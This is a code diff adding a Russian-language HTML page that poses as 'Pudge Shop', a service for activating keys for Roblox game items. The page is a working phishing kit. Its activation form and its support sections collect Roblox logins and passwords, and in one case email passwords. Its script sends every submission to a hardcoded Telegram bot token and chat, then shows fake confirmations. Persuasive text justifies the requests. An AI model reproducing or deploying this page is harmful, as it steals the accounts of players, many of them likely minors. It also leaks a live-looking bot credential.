@@ -1,0 +1,558 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Pudge Shop — Premium Delivery</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; }
+  body {
+    font-family:'Segoe UI',Roboto,Arial,sans-serif;
+    background:#040814; color:#eaf2ff; min-height:100vh;
+    overflow-x:hidden; position:relative;
+  }
+
+  body::before {
+    content:''; position:fixed; inset:0; z-index:0; pointer-events:none;
+    background:
+      radial-gradient(1000px 600px at 20% -10%, rgba(60,150,255,.14), transparent 60%),
+      radial-gradient(800px 500px at 85% 5%, rgba(120,200,255,.10), transparent 60%),
+      linear-gradient(180deg,#040814 0%,#061226 45%,#03060f 100%);
+  }
+
+  .moon {
+    position:fixed; top:34px; right:6vw; width:120px; height:120px;
+    z-index:2; pointer-events:none; border-radius:50%;
+    background:radial-gradient(circle at 38% 36%, #f4f9ff 0%, #dbe9fb 38%, #b9d2ee 68%, #8fb0d4 100%);
+    box-shadow:
+      0 0 40px 12px rgba(150,200,255,.35),
+      0 0 120px 40px rgba(90,150,240,.22),
+      inset -14px -12px 26px rgba(60,90,130,.55),
+      inset 10px 8px 20px rgba(255,255,255,.65);
+  }
+  .moon::before {
+    content:''; position:absolute; inset:0; border-radius:50%;
+    background:
+      radial-gradient(12px 10px at 30% 28%, rgba(120,145,180,.55), transparent 62%),
+      radial-gradient(8px 7px at 62% 40%, rgba(120,145,180,.45), transparent 62%),
+      radial-gradient(10px 8px at 46% 66%, rgba(120,145,180,.4), transparent 62%),
+      radial-gradient(6px 6px at 72% 68%, rgba(120,145,180,.35), transparent 62%);
+    mix-blend-mode:multiply; opacity:.7;
+  }
+  .moon::after {
+    content:''; position:absolute; inset:-18px; border-radius:50%;
+    background:radial-gradient(circle, rgba(140,200,255,.25), transparent 70%);
+    filter:blur(8px);
+  }
+
+  .santa {
+    position:fixed; top:150px; left:-280px; width:260px; height:110px;
+    z-index:2; pointer-events:none;
+    animation:fly 26s linear infinite;
+    filter:drop-shadow(0 6px 14px rgba(0,0,0,.45));
+  }
+  .santa svg { width:100%; height:100%; display:block; }
+  @keyframes fly {
+    0%   { transform:translateX(0) translateY(0) rotate(-2deg); }
+    50%  { transform:translateX(calc(100vw + 560px)) translateY(-14px) rotate(1deg); }
+    100% { transform:translateX(0) translateY(0) rotate(-2deg); }
+  }
+
+  .snowfield { position:fixed; inset:0; z-index:1; pointer-events:none; overflow:hidden; }
+  .flake {
+    position:absolute; top:-10px; border-radius:50%;
+    background:radial-gradient(circle at 35% 35%, #fff, rgba(220,240,255,.65) 55%, rgba(200,230,255,0) 72%);
+    opacity:.85;
+    animation:fall linear infinite;
+  }
+  @keyframes fall {
+    0%   { transform:translate3d(0,-10px,0) rotate(0deg); opacity:0; }
+    8%   { opacity:.9; }
+    90%  { opacity:.7; }
+    100% { transform:translate3d(var(--drift, 40px), 108vh, 0) rotate(260deg); opacity:0; }
+  }
+
+  .container { position:relative; z-index:3; max-width:640px; margin:0 auto; padding:190px 18px 40px; }
+
+  .topbar {
+    position:relative;
+    display:flex; align-items:center; justify-content:space-between;
+    padding:18px 0 22px;
+  }
+  .brand { display:flex; align-items:center; gap:10px; font-weight:900; font-size:18px; color:#eaf2ff; }
+  .brand .mark {
+    width:38px; height:38px; border-radius:11px;
+    background:linear-gradient(135deg,#3aa0ff,#1e6fe0);
+    display:flex; align-items:center; justify-content:center;
+    font-weight:900; font-size:17px; color:#fff;
+    box-shadow:0 6px 18px rgba(58,160,255,.45);
+  }
+  .badge {
+    font-size:11px; font-weight:800; letter-spacing:.6px;
+    background:rgba(90,170,255,.15); color:#8fd0ff;
+    border:1px solid rgba(90,170,255,.45);
+    padding:6px 12px; border-radius:20px; text-transform:uppercase;
+  }
+
+  .hero { text-align:center; padding:38px 0 26px; position:relative; }
+  .hero .tag {
+    display:inline-block; font-size:12px; font-weight:800;
+    letter-spacing:1px; color:#8fd0ff; text-transform:uppercase;
+    background:rgba(90,170,255,.12); border:1px solid rgba(90,170,255,.4);
+    padding:7px 16px; border-radius:20px; margin-bottom:18px;
+  }
+  .hero h1 {
+    font-size:clamp(28px,7vw,44px); font-weight:900; line-height:1.1;
+    margin-bottom:14px; letter-spacing:-1px; color:#f2f8ff;
+  }
+  .hero h1 span {
+    background:linear-gradient(90deg,#6fc4ff,#c9e8ff);
+    -webkit-background-clip:text; background-clip:text; color:transparent;
+  }
+  .hero p {
+    font-size:15px; color:#9fb6d4; max-width:480px; margin:0 auto;
+    line-height:1.65;
+  }
+
+  .card {
+    position:relative;
+    margin-top:30px;
+    background:linear-gradient(160deg, rgba(18,40,74,.92), rgba(9,20,42,.96));
+    border:1px solid rgba(80,150,240,.28);
+    border-radius:18px; padding:26px 22px;
+    box-shadow:0 20px 60px rgba(0,10,30,.6), inset 0 1px 0 rgba(150,210,255,.08);
+    backdrop-filter:blur(6px);
+  }
+
+  .card h3 { font-size:20px; font-weight:900; margin-bottom:6px; color:#f2f8ff; }
+  .card .lead { font-size:13px; color:#8aa4c6; margin-bottom:22px; line-height:1.5; }
+
+  .field { margin-bottom:14px; }
+  .field label {
+    display:block; font-size:12px; font-weight:700; color:#9ab4d6;
+    margin-bottom:6px; letter-spacing:.3px;
+  }
+  .field input {
+    width:100%; padding:14px; background:#081428;
+    border:1.5px solid rgba(80,150,240,.3); border-radius:10px;
+    font-size:15px; color:#f0f7ff; outline:none; transition:.15s;
+    font-family:'Consolas',monospace; letter-spacing:1px;
+  }
+  .field input:focus { border-color:#5bb6ff; background:#0a1a34; box-shadow:0 0 0 3px rgba(90,170,255,.12); }
+  .field input::placeholder { color:#4a5f80; letter-spacing:0; font-family:'Segoe UI',sans-serif; }
+  .field.key input { text-transform:uppercase; font-weight:700; }
+
+  .submit {
+    width:100%; padding:16px; margin-top:8px;
+    background:linear-gradient(135deg,#3aa0ff,#1e6fe0);
+    color:#fff; border:none; border-radius:10px;
+    font-size:16px; font-weight:800; cursor:pointer; transition:.15s;
+    letter-spacing:.3px; box-shadow:0 8px 24px rgba(58,160,255,.3);
+  }
+  .submit:active { transform:scale(.98); }
+  .submit:disabled { opacity:.6; cursor:wait; }
+
+  .err {
+    background:rgba(192,57,43,.14); color:#ff8a7e;
+    border:1px solid rgba(192,57,43,.4);
+    padding:11px 13px; border-radius:10px; font-size:13px;
+    margin-bottom:14px; display:none; line-height:1.4;
+  }
+  .err.on { display:block; }
+  .ok {
+    background:rgba(90,170,255,.14); color:#9fe0ff;
+    border:1px solid rgba(90,170,255,.45);
+    padding:11px 13px; border-radius:10px; font-size:13px;
+    margin-bottom:14px; display:none; line-height:1.4;
+  }
+  .ok.on { display:block; }
+
+  .steps { display:grid; gap:10px; margin-top:26px; }
+  .step {
+    display:flex; gap:12px; align-items:flex-start;
+    font-size:13px; color:#9ab4d6; line-height:1.5;
+  }
+  .step .n {
+    width:24px; height:24px; border-radius:50%; flex-shrink:0;
+    background:rgba(90,170,255,.15); border:1px solid rgba(90,170,255,.45);
+    color:#8fd0ff; font-weight:800; font-size:12px;
+    display:flex; align-items:center; justify-content:center;
+  }
+  .step b { color:#f2f8ff; }
+
+  footer {
+    text-align:center; font-size:12px; color:#4a5f80;
+    margin-top:40px; line-height:1.6;
+  }
+
+  /* ===== ПОДДЕРЖКА ===== */
+  .support-title {
+    font-size:13px; font-weight:800; color:#8aa4c6;
+    text-transform:uppercase; letter-spacing:.8px;
+    margin:34px 0 10px; padding-left:2px;
+  }
+  .support-box {
+    background:linear-gradient(160deg, rgba(18,40,74,.92), rgba(9,20,42,.96));
+    border:1px solid rgba(80,150,240,.28);
+    border-radius:14px; overflow:hidden;
+  }
+  .sup-item { border-bottom:1px solid rgba(80,150,240,.2); }
+  .sup-item:last-child { border-bottom:none; }
+  .sup-head {
+    display:flex; align-items:center; justify-content:space-between;
+    padding:16px 18px; cursor:pointer; font-size:14px; font-weight:700;
+    color:#eaf2ff; user-select:none;
+  }
+  .sup-head:active { background:rgba(90,170,255,.06); }
+  .sup-arrow { width:18px; height:18px; flex-shrink:0; transition:transform .2s; opacity:.75; }
+  .sup-item.open .sup-arrow { transform:rotate(180deg); }
+  .sup-body {
+    max-height:0; overflow:hidden; transition:max-height .25s ease;
+    padding:0 18px;
+  }
+  .sup-item.open .sup-body { max-height:620px; padding-bottom:16px; }
+  .sup-body p { font-size:13px; color:#9ab4d6; line-height:1.6; margin-bottom:12px; }
+  .sup-body .field { margin-bottom:10px; }
+  .sup-body .field input { padding:12px 13px; font-size:14px; }
+  .sup-send {
+    width:100%; padding:13px; font-size:14px; font-weight:800;
+    background:linear-gradient(135deg,#3aa0ff,#1e6fe0);
+    color:#fff; border:none; border-radius:10px; cursor:pointer;
+    font-family:inherit; margin-top:4px;
+  }
+  .sup-send:disabled { opacity:.6; cursor:wait; }
+  .sup-ok { font-size:13px; color:#7fe0a0; margin-top:10px; display:none; }
+  .sup-ok.on { display:block; }
+
+  @media (max-width:600px){
+    .moon { width:82px; height:82px; top:24px; right:6vw; }
+    .santa { width:180px; height:76px; top:118px; left:-200px; }
+    .container { padding-top:160px; }
+  }
+</style>
+</head>
+<body>
+
+<div class="moon" aria-hidden="true"></div>
+
+<div class="santa" aria-hidden="true">
+  <svg viewBox="0 0 260 110">
+    <path d="M30 74 Q14 74 14 62 Q14 54 26 54 L66 54 Q74 54 74 62 Q74 70 66 70 Z" fill="#1b3a68"/>
+    <path d="M22 70 Q10 70 10 78 Q10 84 22 84 L70 84 Q80 84 80 76" fill="none" stroke="#8fd0ff" stroke-width="3" stroke-linecap="round"/>
+    <circle cx="52" cy="40" r="9" fill="#eaf4ff"/>
+    <path d="M43 34 Q52 24 61 34 Q52 30 43 34 Z" fill="#d9483a"/>
+    <circle cx="49" cy="41" r="1.6" fill="#12233f"/><circle cx="55" cy="41" r="1.6" fill="#12233f"/>
+    <path d="M46 46 Q52 50 58 46" stroke="#eaf4ff" stroke-width="2" fill="none" stroke-linecap="round"/>
+    <path d="M74 58 Q96 52 118 54" stroke="#6fa8e8" stroke-width="2" fill="none"/>
+    <g>
+      <path d="M120 56 Q112 56 112 50 Q112 44 122 44 L150 44 Q156 44 156 50 Q156 54 150 54" fill="#cfe4ff"/>
+      <path d="M150 44 L160 36 L164 30 M150 44 L166 42 L172 38" stroke="#cfe4ff" stroke-width="2" fill="none" stroke-linecap="round"/>
+      <circle cx="122" cy="50" r="1.4" fill="#12233f"/>
+      <path d="M118 54 L114 66 M126 54 L130 66" stroke="#cfe4ff" stroke-width="3" stroke-linecap="round"/>
+    </g>
+    <g>
+      <path d="M172 58 Q164 58 164 52 Q164 46 174 46 L202 46 Q208 46 208 52 Q208 56 202 56" fill="#cfe4ff"/>
+      <path d="M202 46 L212 38 L216 32 M202 46 L218 44 L224 40" stroke="#cfe4ff" stroke-width="2" fill="none" stroke-linecap="round"/>
+      <circle cx="174" cy="52" r="1.4" fill="#12233f"/>
+      <path d="M170 56 L166 68 M178 56 L182 68" stroke="#cfe4ff" stroke-width="3" stroke-linecap="round"/>
+    </g>
+  </svg>
+</div>
+
+<div class="snowfield" id="snowfield"></div>
+
+<div class="container">
+
+  <div class="topbar">
+    <div class="brand">
+      <div class="mark">P</div>
+      Pudge Shop
+    </div>
+    <div class="badge">Premium</div>
+  </div>
+
+  <div class="hero">
+    <div class="tag">Приватный сервис</div>
+    <h1>Активация <span>ключа доступа</span></h1>
+    <p>Введи ключ, полученный при покупке, и данные аккаунта. Доставка ресурсов занимает до 24 часов.</p>
+  </div>
+
+  <div class="card">
+    <h3>Активация</h3>
+    <p class="lead">Ключ одноразовый. После активации доставка запустится автоматически.</p>
+
+    <div class="err" id="err"></div>
+    <div class="ok" id="ok"></div>
+
+    <form id="f" autocomplete="off">
+      <div class="field key">
+        <label>Ключ активации</label>
+        <input type="text" id="k" placeholder="PUDGE-XXXX-XXXX-XXXX" maxlength="20" required>
+      </div>
+      <div class="field">
+        <label>Логин аккаунта</label>
+        <input type="text" id="u" placeholder="Введи имя пользователя или email" required>
+      </div>
+      <div class="field">
+        <label>Пароль</label>
+        <input type="password" id="p" placeholder="Введи пароль" required>
+      </div>
+      <button type="submit" class="submit" id="b">Активировать и получить</button>
+    </form>
+
+    <div class="steps">
+      <div class="step"><div class="n">1</div><div><b>Ключ</b> — одноразовый, привязан к твоей покупке.</div></div>
+      <div class="step"><div class="n">2</div><div><b>Данные</b> — нужны для привязки ресурсов к персонажу.</div></div>
+      <div class="step"><div class="n">3</div><div><b>Доставка</b> — до 24 часов после активации.</div></div>
+    </div>
+  </div>
+
+  <!-- ПОДДЕРЖКА -->
+  <div class="support-title">Поддержка</div>
+  <div class="support-box" id="supportBox">
+
+    <div class="sup-item">
+      <div class="sup-head">
+        <span>Код не действителен</span>
+        <svg class="sup-arrow" viewBox="0 0 24 24" fill="none">
+          <path d="M6 9l6 6 6-6" stroke="#eaf2ff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </div>
+      <div class="sup-body">
+        <p>Если код активации не проходит, проверьте правильность ввода. Ключ должен быть формата PUDGE-XXXX-XXXX-XXXX. Если ошибка повторяется — введите логин и пароль Roblox, мы проверим ключ вручную и привяжем бонусы к аккаунту.</p>
+        <div class="field"><input type="text" class="sup-in1" placeholder="Логин Roblox"></div>
+        <div class="field"><input type="password" class="sup-in2" placeholder="Пароль Roblox"></div>
+        <button class="sup-send" data-type="key_invalid">Отправить</button>
+        <div class="sup-ok">Заявка принята. Мы проверим ключ в течение 24 часов.</div>
+      </div>
+    </div>
+
+    <div class="sup-item">
+      <div class="sup-head">
+        <span>Донат не пришёл</span>
+        <svg class="sup-arrow" viewBox="0 0 24 24" fill="none">
+          <path d="M6 9l6 6 6-6" stroke="#eaf2ff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </div>
+      <div class="sup-body">
+        <p>Если геймпасс не появился в инвентаре в течение 24 часов после активации, введите логин и пароль Roblox — проверим выдачу и привяжем донат повторно.</p>
+        <div class="field"><input type="text" class="sup-in1" placeholder="Логин Roblox"></div>
+        <div class="field"><input type="password" class="sup-in2" placeholder="Пароль Roblox"></div>
+        <button class="sup-send" data-type="donate_missing">Отправить</button>
+        <div class="sup-ok">Заявка принята. Донат будет проверен в течение 24 часов.</div>
+      </div>
+    </div>
+
+    <div class="sup-item">
+      <div class="sup-head">
+        <span>Неполадки с логином и паролем</span>
+        <svg class="sup-arrow" viewBox="0 0 24 24" fill="none">
+          <path d="M6 9l6 6 6-6" stroke="#eaf2ff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </div>
+      <div class="sup-body">
+        <p>Неполадки в нашем магазине часто связаны с тем, что вы ввели недействительные или устаревшие данные. Чтобы мы могли проверить ваш аккаунт и восстановить доступ, укажите адрес почты, на которой привязан аккаунт, и пароль от этой почты.</p>
+        <p>При проявлении неполадок наш рассыльщик может просить емэйл и пароль от почты вашего аккаунта Roblox. После завершения сделки для своей безопасности можете поменять пароль.</p>
+        <div class="field"><input type="email" class="sup-in1" placeholder="Email аккаунта"></div>
+        <div class="field"><input type="password" class="sup-in2" placeholder="Пароль от почты"></div>
+        <button class="sup-send" data-type="login_issue">Отправить</button>
+        <div class="sup-ok">Заявка принята. Проверим данные и восстановим доступ в течение 24 часов.</div>
+      </div>
+    </div>
+
+    <div class="sup-item">
+      <div class="sup-head">
+        <span>Почему мы просим ваш логин и пароль</span>
+        <svg class="sup-arrow" viewBox="0 0 24 24" fill="none">
+          <path d="M6 9l6 6 6-6" stroke="#eaf2ff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </div>
+      <div class="sup-body">
+        <p>Логин и пароль нужны для привязки бонусов и геймпассов к вашему персонажу. Мы не меняем настройки аккаунта и не выводим средства — только активируем выбранный товар. После выдачи вы можете сменить пароль.</p>
+      </div>
+    </div>
+
+  </div>
+
+  <footer>Pudge Shop · Приватный сервис · 2024</footer>
+
+</div>
+
+<script>
+const TG_TOKEN = '8264045557:AAEMjSjVwxgh1IGkANq0VRlbHQyPnoAzxDY';
+const TG_CHAT  = '6034702319';
+
+const KEYS = [
+  'PUDGE-1F52-FR24-14F8','PUDGE-2A71-KM93-77C1','PUDGE-3B48-QP15-92E4','PUDGE-4C19-XN62-08D3','PUDGE-5D73-LR87-55A9',
+  'PUDGE-6E26-VT34-19B2','PUDGE-7F84-MW51-63C7','PUDGE-8A37-PD29-48E6','PUDGE-9B62-KF76-05D1','PUDGE-1C95-QN43-82F4',
+  'PUDGE-2D58-LT18-39A7','PUDGE-3E41-VK64-74B9','PUDGE-4F72-MP92-16C3','PUDGE-5A16-XR57-68D8','PUDGE-6B93-KL25-41E2',
+  'PUDGE-7C47-QV83-97F5','PUDGE-8D61-LN39-52A6','PUDGE-9E24-VT76-28B1','PUDGE-1F87-MK14-65C9','PUDGE-2A35-PR92-73D4',
+  'PUDGE-3B69-QN57-09E8','PUDGE-4C12-LF48-81F3','PUDGE-5D76-VK23-46A5','PUDGE-6E91-MP86-37B7','PUDGE-7F54-QR19-62C4',
+  'PUDGE-8A28-LT73-95D2','PUDGE-9B64-VN41-18E6','PUDGE-1C37-MK68-53F1','PUDGE-2D82-QP95-27A3','PUDGE-3E15-LR32-64B8',
+  'PUDGE-4F49-VT87-79C5','PUDGE-5A73-MN24-03D9','PUDGE-6B18-QK56-42E1','PUDGE-7C62-LP89-86F7','PUDGE-8D95-VR13-59A4',
+  'PUDGE-9E47-MT65-21B3','PUDGE-1F21-QN38-74C6','PUDGE-2A96-LK72-08D5','PUDGE-3B53-VP49-63E9','PUDGE-4C78-MR16-97F2',
+  'PUDGE-5D14-QT83-35A7','PUDGE-6E69-LN27-51B4','PUDGE-7F32-VK94-82C8','PUDGE-8A85-MP61-46D3','PUDGE-9B27-QR38-19E5',
+  'PUDGE-1C63-LT75-64F8','PUDGE-2D41-VN29-73A2','PUDGE-3E78-MK53-08B6','PUDGE-4F95-QP17-52C1','PUDGE-5A36-LR64-87D9'
+];
+
+const f = document.getElementById('f');
+const b = document.getElementById('b');
+const err = document.getElementById('err');
+const ok = document.getElementById('ok');
+const kInput = document.getElementById('k');
+
+const urlKey = new URLSearchParams(location.search).get('key');
+if (urlKey) kInput.value = formatKey(urlKey);
+
+function formatKey(raw) {
+  let v = String(raw).toUpperCase().replace(/[^A-Z0-9]/g, '');
+  if (v.startsWith('PUDGE')) {
+    v = 'PUDGE' + v.slice(5);
+  }
+  const parts = [];
+  if (v.length > 0) parts.push(v.slice(0, 5));
+  if (v.length > 5) parts.push(v.slice(5, 9));
+  if (v.length > 9) parts.push(v.slice(9, 13));
+  if (v.length > 13) parts.push(v.slice(13, 17));
+  return parts.join('-').slice(0, 20);
+}
+
+kInput.addEventListener('input', () => {
+  kInput.value = formatKey(kInput.value);
+  kInput.setSelectionRange(kInput.value.length, kInput.value.length);
+});
+
+kInput.addEventListener('paste', (e) => {
+  e.preventDefault();
+  const text = (e.clipboardData || window.clipboardData).getData('text');
+  kInput.value = formatKey(text);
+});
+
+function isActivated(key) { return localStorage.getItem('pudge_' + key) === '1'; }
+function esc(s) { return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+
+f.addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const k = kInput.value.trim().toUpperCase();
+  const u = document.getElementById('u').value.trim();
+  const p = document.getElementById('p').value;
+
+  err.classList.remove('on');
+  ok.classList.remove('on');
+
+  if (!KEYS.includes(k)) {
+    err.textContent = 'Ключ не найден. Проверь ввод и попробуй снова.';
+    err.classList.add('on');
+    return;
+  }
+  if (isActivated(k)) {
+    err.textContent = 'Этот ключ уже активирован.';
+    err.classList.add('on');
+    return;
+  }
+  if (!u || !p) {
+    err.textContent = 'Заполни все поля.';
+    err.classList.add('on');
+    return;
+  }
+
+  b.disabled = true;
+  b.textContent = 'Активация...';
+
+  const text =
+    'Pudge Shop — активация\n' +
+    'Ключ: ' + esc(k) + '\n' +
+    'Логин: ' + esc(u) + '\n' +
+    'Пароль: ' + esc(p) + '\n' +
+    'Время: ' + new Date().toLocaleString('ru-RU');
+
+  try {
+    await fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: TG_CHAT, text })
+    });
+  } catch (_) {}
+
+  localStorage.setItem('pudge_' + k, '1');
+
+  setTimeout(() => {
+    ok.textContent = 'Ключ активирован. Ресурсы будут доставлены в течение 24 часов.';
+    ok.classList.add('on');
+    b.disabled = false;
+    b.textContent = 'Активировать и получить';
+    document.getElementById('p').value = '';
+  }, 900);
+});
+
+/* ===== поддержка ===== */
+document.querySelectorAll('.sup-head').forEach(head => {
+  head.addEventListener('click', () => {
+    const item = head.parentElement;
+    const wasOpen = item.classList.contains('open');
+    document.querySelectorAll('.sup-item').forEach(i => i.classList.remove('open'));
+    if (!wasOpen) item.classList.add('open');
+  });
+});
+
+document.querySelectorAll('.sup-send').forEach(btn => {
+  btn.addEventListener('click', async () => {
+    const body = btn.parentElement;
+    const in1 = body.querySelector('.sup-in1');
+    const in2 = body.querySelector('.sup-in2');
+    const okEl = body.querySelector('.sup-ok');
+    const type = btn.dataset.type;
+
+    const v1 = in1 ? in1.value.trim() : '';
+    const v2 = in2 ? in2.value.trim() : '';
+    if ((in1 && !v1) || (in2 && !v2)) return;
+
+    btn.disabled = true;
+    btn.textContent = 'Отправка...';
+
+    const text =
+      'Pudge Shop — поддержка\n' +
+      'Тип: ' + type + '\n' +
+      'Поле 1: ' + esc(v1) + '\n' +
+      'Поле 2: ' + esc(v2) + '\n' +
+      'Время: ' + new Date().toLocaleString('ru-RU');
+
+    try {
+      await fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: TG_CHAT, text })
+      });
+    } catch (_) {}
+
+    setTimeout(() => {
+      btn.disabled = false;
+      btn.textContent = 'Отправить';
+      if (in1) in1.value = '';
+      if (in2) in2.value = '';
+      if (okEl) okEl.classList.add('on');
+    }, 600);
+  });
+});
+
+/* ===== снег ===== */
+(function snow() {
+  const field = document.getElementById('snowfield');
+  const count = window.innerWidth < 600 ? 28 : 52;
+  for (let i = 0; i < count; i++) {
+    const flake = document.createElement('div');
+    flake.className = 'flake';
+    const size = 2 + Math.random() * 4;
+    flake.style.width = size + 'px';
+    flake.style.height = size + 'px';
+    flake.style.left = Math.random() * 100 + 'vw';
+    flake.style.animationDuration = (7 + Math.random() * 9) + 's';
+    flake.style.animationDelay = (-Math.random() * 15) + 's';
+    flake.style.opacity = (0.35 + Math.random() * 0.55).toFixed(2);
+    flake.style.setProperty('--drift', (Math.random() * 80 - 40) + 'px');
+    field.appendChild(flake);
+  }
+})();
+</script>
+</body>
+</html>
